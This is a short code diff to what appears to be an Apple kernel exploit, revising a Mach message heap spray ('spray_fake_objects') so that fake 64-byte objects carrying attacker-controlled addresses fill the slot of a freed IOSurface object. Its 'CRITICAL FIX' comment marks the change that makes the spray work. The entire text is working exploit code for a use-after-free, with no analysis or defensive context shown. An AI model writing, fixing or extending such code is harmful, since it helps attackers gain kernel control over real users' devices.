@@ -234,14 +234,14 @@ static int spraySurfaces(int n, int vary) {
   return made;
 }
 
-// Add this right after the #import statements
 static void spray_fake_objects(int count, uint64_t addr_offset_0, uint64_t addr_offset_8) {
-    mach_port_t port;
-    mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &port);
-    
-    // Adjust size to match the freed object. 
-    // Start with 32 bytes (4 uint64_t). If it misses, try 64 bytes.
-    uint64_t payload[4] = { addr_offset_0, addr_offset_8, 0x4141414141414141, 0x4242424242424242 };
+    // 64 bytes (8 uint64_t) to match the IOSurface object size
+    uint64_t payload[8] = { 
+        addr_offset_0, addr_offset_8, 
+        0x4141414141414141, 0x4242424242424242, 
+        0x4343434343434343, 0x4444444444444444, 
+        0x4545454545454545, 0x4646464646464646 
+    };
     
     struct {
         mach_msg_header_t header;
@@ -251,7 +251,6 @@ static void spray_fake_objects(int count, uint64_t addr_offset_0, uint64_t addr_
     
     msg.header.msgh_bits = MACH_MSGH_BITS(MACH_MSG_TYPE_MAKE_SEND, 0) | MACH_MSGH_BITS_COMPLEX;
     msg.header.msgh_size = sizeof(msg);
-    msg.header.msgh_remote_port = port;
     msg.header.msgh_local_port = MACH_PORT_NULL;
     msg.body.msgh_descriptor_count = 1;
     msg.desc.address = payload;
@@ -261,6 +260,13 @@ static void spray_fake_objects(int count, uint64_t addr_offset_0, uint64_t addr_
     msg.desc.type = MACH_MSG_OOL_DESCRIPTOR;
 
     for (int i = 0; i < count; i++) {
+        mach_port_t port;
+        mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &port);
+        
+        // CRITICAL FIX: Insert send right so mach_msg doesn't fail
+        mach_port_insert_right(mach_task_self(), port, port, MACH_MSG_TYPE_MAKE_SEND);
+        
+        msg.header.msgh_remote_port = port;
         mach_msg(&msg.header, MACH_SEND_MSG, msg.header.msgh_size, 0, MACH_PORT_NULL, 0, 0);
     }
 }
